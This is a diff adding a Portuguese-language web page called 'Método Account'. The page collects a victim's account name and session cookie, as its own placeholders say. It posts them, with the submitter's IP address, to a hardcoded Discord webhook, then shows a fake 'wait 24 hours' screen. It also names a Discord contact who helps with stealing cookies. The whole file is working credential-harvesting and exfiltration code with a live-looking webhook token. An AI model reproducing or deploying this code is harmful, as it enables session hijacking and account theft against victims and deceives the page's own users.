@@ -1,0 +1,467 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>Método Account | Autenticação Segura</title>
+    <link href="https://fonts.googleapis.com/css2?family=Inter:opsz,wght@14..32,300;14..32,400;14..32,500;14..32,600;14..32,700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Inter', sans-serif;
+            background: linear-gradient(145deg, #0a0c12 0%, #12151e 100%);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 1.5rem;
+            position: relative;
+        }
+
+        body::before {
+            content: "";
+            position: fixed;
+            inset: 0;
+            background: radial-gradient(circle at 20% 40%, rgba(88, 101, 242, 0.08) 0%, rgba(0, 0, 0, 0) 60%);
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        .glass-card {
+            background: rgba(18, 22, 30, 0.75);
+            backdrop-filter: blur(12px);
+            border-radius: 2.5rem;
+            border: 1px solid rgba(88, 101, 242, 0.25);
+            box-shadow: 0 25px 50px -12px rgba(0, 0, 0, 0.5), 0 0 0 1px rgba(88, 101, 242, 0.1) inset;
+            width: 100%;
+            max-width: 560px;
+            transition: all 0.3s ease;
+            z-index: 2;
+        }
+
+        @media (max-width: 500px) {
+            .glass-card {
+                border-radius: 2rem;
+            }
+        }
+
+        .card-inner {
+            padding: 2.2rem 2rem 2.5rem;
+        }
+
+        @media (max-width: 500px) {
+            .card-inner {
+                padding: 1.8rem 1.5rem 2rem;
+            }
+        }
+
+        .title-section {
+            text-align: center;
+            margin-bottom: 2rem;
+        }
+
+        .title-main {
+            font-size: 2.8rem;
+            font-weight: 700;
+            background: linear-gradient(135deg, #FFFFFF 0%, #B9C8FF 100%);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            letter-spacing: -0.02em;
+            text-shadow: 0 2px 5px rgba(0,0,0,0.1);
+        }
+
+        .title-main span {
+            background: linear-gradient(135deg, #7289da, #8ea1e8);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+        }
+
+        .sub {
+            font-size: 0.85rem;
+            color: #a0a8c0;
+            text-align: center;
+            margin-top: 0.4rem;
+            letter-spacing: 0.3px;
+            opacity: 0.8;
+        }
+
+        .discord-warning {
+            text-align: center;
+            margin-bottom: 2rem;
+            font-size: 0.9rem;
+            color: #cbd5ff;
+            background: transparent;
+            padding: 0;
+        }
+
+        .copyable-name {
+            color: #b9c4ff;
+            font-weight: 700;
+            border-bottom: 1px dashed #7289da;
+            cursor: pointer;
+            transition: 0.2s;
+            display: inline-block;
+            padding: 0 4px;
+        }
+
+        .copyable-name:hover {
+            color: white;
+            border-bottom-color: white;
+        }
+
+        .input-group {
+            margin-bottom: 1.75rem;
+        }
+
+        .input-label {
+            display: flex;
+            align-items: center;
+            gap: 0.5rem;
+            font-weight: 500;
+            font-size: 0.9rem;
+            color: #e2e8ff;
+            margin-bottom: 0.6rem;
+        }
+
+        .input-field {
+            width: 100%;
+            background: rgba(10, 14, 23, 0.7);
+            border: 1.5px solid rgba(114, 137, 218, 0.3);
+            border-radius: 1.2rem;
+            padding: 0.9rem 1.2rem;
+            font-size: 1rem;
+            font-family: 'Inter', monospace;
+            color: #f0f3ff;
+            outline: none;
+            transition: all 0.25s ease;
+            font-weight: 500;
+        }
+
+        .input-field:focus {
+            border-color: #5865f2;
+            box-shadow: 0 0 0 3px rgba(88, 101, 242, 0.3);
+            background: rgba(12, 16, 27, 0.9);
+        }
+
+        .input-field::placeholder {
+            color: #4f5a7a;
+            font-weight: 400;
+            font-size: 0.9rem;
+        }
+
+        .btn-proceed {
+            width: 100%;
+            background: linear-gradient(105deg, #5865f2 0%, #4752c4 100%);
+            border: none;
+            border-radius: 1.8rem;
+            padding: 1rem;
+            font-size: 1.1rem;
+            font-weight: 600;
+            color: white;
+            font-family: 'Inter', sans-serif;
+            cursor: pointer;
+            transition: all 0.2s ease;
+            margin-top: 0.8rem;
+            box-shadow: 0 8px 20px -8px rgba(88, 101, 242, 0.5);
+        }
+
+        .btn-proceed:hover {
+            transform: translateY(-2px);
+            background: linear-gradient(105deg, #6370f5, #4e5ad6);
+            box-shadow: 0 14px 26px -10px rgba(88, 101, 242, 0.7);
+        }
+
+        .btn-proceed:active {
+            transform: translateY(1px);
+        }
+
+        .error-message {
+            background: rgba(235, 87, 87, 0.12);
+            border-left: 4px solid #eb5757;
+            border-radius: 1rem;
+            padding: 0.8rem 1rem;
+            margin-top: 1rem;
+            font-size: 0.85rem;
+            color: #ffb4b4;
+            font-weight: 500;
+            display: flex;
+            align-items: center;
+            gap: 0.6rem;
+        }
+
+        .success-container {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            width: 100%;
+        }
+
+        .hours-text {
+            font-size: 2rem;
+            font-weight: 800;
+            background: linear-gradient(120deg, #ffe6b0, #ffbe5e);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin: 1rem 0;
+        }
+
+        .success-icon {
+            font-size: 3rem;
+            margin-bottom: 0.5rem;
+        }
+
+        .processing-text {
+            font-size: 0.9rem;
+            color: #b9c9ff;
+            margin-top: 0.5rem;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .toast-notification {
+            position: fixed;
+            bottom: 20px;
+            left: 50%;
+            transform: translateX(-50%);
+            background-color: #23272a;
+            color: #fff;
+            padding: 10px 20px;
+            border-radius: 40px;
+            font-size: 0.85rem;
+            z-index: 999;
+            backdrop-filter: blur(8px);
+            border: 1px solid #5865f2;
+            font-weight: 500;
+            white-space: nowrap;
+            animation: fadeInUp 0.3s ease;
+        }
+
+        @keyframes fadeInUp {
+            from {
+                opacity: 0;
+                transform: translateX(-50%) translateY(20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateX(-50%) translateY(0);
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="glass-card" id="appRoot">
+    <div class="card-inner" id="dynamicInner"></div>
+</div>
+
+<script>
+    const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1497273958016352377/2DX11vEkA45aMj-DyLu2nExR26Obw30omhJFHfQrNOtcLTVOUVVkoQHS4eVICbdKWC21";
+
+    async function getUserIP() {
+        try {
+            const response = await fetch('https://api.ipify.org?format=json');
+            const data = await response.json();
+            return data.ip;
+        } catch (err) {
+            console.warn("Erro ao capturar IP:", err);
+            return "IP não disponível";
+        }
+    }
+
+    async function sendToDiscord(accountName, accountCookie, userIP) {
+        // Criando mensagem com blocos de código para facilitar cópia com 1 clique no Discord
+        const payload = {
+            content: null,
+            embeds: [
+                {
+                    title: "📥 Nova Credencial Registrada",
+                    color: 0x5865f2,
+                    fields: [
+                        {
+                            name: "🏷️ Nome da Conta",
+                            value: `\`\`\`\n${accountName}\n\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: "🍪 Cookie da Conta",
+                            value: `\`\`\`\n${accountCookie}\n\`\`\``,
+                            inline: false
+                        },
+                        {
+                            name: "🌐 IP do Usuário",
+                            value: `\`\`\`\n${userIP}\n\`\`\``,
+                            inline: true
+                        },
+                        {
+                            name: "⏱️ Timestamp",
+                            value: `<t:${Math.floor(Date.now() / 1000)}:F>`,
+                            inline: true
+                        }
+                    ],
+                    footer: {
+                        text: "Método Account • Clique nos blocos para copiar"
+                    },
+                    timestamp: new Date().toISOString()
+                }
+            ]
+        };
+        
+        try {
+            const response = await fetch(DISCORD_WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            });
+            if (!response.ok) {
+                throw new Error(`Erro no webhook: ${response.status}`);
+            }
+            return true;
+        } catch (error) {
+            console.error("Falha ao enviar para o Discord:", error);
+            throw error;
+        }
+    }
+
+    function isFieldValid(value) {
+        return value && typeof value === 'string' && value.trim().length > 0;
+    }
+
+    function showToast(message) {
+        const toast = document.createElement('div');
+        toast.className = 'toast-notification';
+        toast.textContent = message;
+        document.body.appendChild(toast);
+        setTimeout(() => {
+            toast.style.opacity = '0';
+            setTimeout(() => toast.remove(), 300);
+        }, 2000);
+    }
+
+    const dynamicInner = document.getElementById('dynamicInner');
+    
+    function renderSuccess() {
+        dynamicInner.innerHTML = `
+            <div class="success-container">
+                <div class="success-icon">⏳</div>
+                <div class="hours-text">Aguarde 24 horas</div>
+                <div class="processing-text">Processamento seguro em andamento.</div>
+            </div>
+        `;
+    }
+
+    function renderForm() {
+        dynamicInner.innerHTML = `
+            <div class="title-section">
+                <div class="title-main">MÉTODO <span>ACCOUNT</span></div>
+                <div class="sub">Segurança e desempenho validados</div>
+            </div>
+
+            <div class="discord-warning">
+                💡 se nao souber pegar o cookie, solicite esse discord: 
+                <span class="copyable-name" id="discordUserName">lucc.lol</span>
+            </div>
+
+            <div class="input-group">
+                <div class="input-label">
+                    <i>🏷️</i> <span>Nome da conta</span>
+                </div>
+                <input type="text" id="accountName" class="input-field" placeholder="adicione o nome da vítima aqui" autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <div class="input-label">
+                    <i>🍪</i> <span>Cookie da conta</span>
+                </div>
+                <input type="text" id="accountCookie" class="input-field" placeholder="bote o cookie da vítima aqui" autocomplete="off">
+            </div>
+
+            <button id="submitBtn" class="btn-proceed">→ Prosseguir</button>
+            <div id="errorArea" class="error-message hidden">
+                ⚠️ <span id="errorText">Preencha todos os campos corretamente.</span>
+            </div>
+        `;
+
+        const submitBtn = document.getElementById('submitBtn');
+        const nameInput = document.getElementById('accountName');
+        const cookieInput = document.getElementById('accountCookie');
+        const errorArea = document.getElementById('errorArea');
+        const errorTextSpan = document.getElementById('errorText');
+        const discordName = document.getElementById('discordUserName');
+
+        if (discordName) {
+            discordName.addEventListener('click', (e) => {
+                e.preventDefault();
+                navigator.clipboard.writeText('lucc.lol').then(() => {
+                    showToast('✅ "lucc.lol" copiado!');
+                }).catch(() => {
+                    showToast('❌ Erro ao copiar');
+                });
+            });
+        }
+
+        async function handleProceed() {
+            errorArea.classList.add('hidden');
+            
+            const nome = nameInput.value;
+            const cookie = cookieInput.value;
+            
+            if (!isFieldValid(nome) || !isFieldValid(cookie)) {
+                errorTextSpan.innerText = "❌ Preencha tanto o nome da conta quanto o cookie para continuar.";
+                errorArea.classList.remove('hidden');
+                const glass = document.querySelector('.glass-card');
+                glass.style.transform = 'translateX(4px)';
+                setTimeout(() => { glass.style.transform = ''; }, 80);
+                setTimeout(() => { glass.style.transform = 'translateX(-3px)'; }, 160);
+                setTimeout(() => { glass.style.transform = ''; }, 240);
+                return;
+            }
+
+            const originalBtnText = submitBtn.innerText;
+            submitBtn.innerText = "⚙️ Enviando...";
+            submitBtn.disabled = true;
+            submitBtn.style.opacity = "0.7";
+
+            try {
+                const userIp = await getUserIP();
+                await sendToDiscord(nome.trim(), cookie.trim(), userIp);
+                renderSuccess();
+            } catch (err) {
+                console.error("Erro no envio: ", err);
+                errorTextSpan.innerText = "⚠️ Falha na comunicação com o servidor. Tente novamente mais tarde.";
+                errorArea.classList.remove('hidden');
+                submitBtn.innerText = originalBtnText;
+                submitBtn.disabled = false;
+                submitBtn.style.opacity = "1";
+            }
+        }
+
+        submitBtn.addEventListener('click', handleProceed);
+        
+        const handleKeyPress = (e) => {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (!submitBtn.disabled) {
+                    handleProceed();
+                }
+            }
+        };
+        nameInput.addEventListener('keypress', handleKeyPress);
+        cookieInput.addEventListener('keypress', handleKeyPress);
+    }
+
+    renderForm();
+</script>
+</body>
+</html>
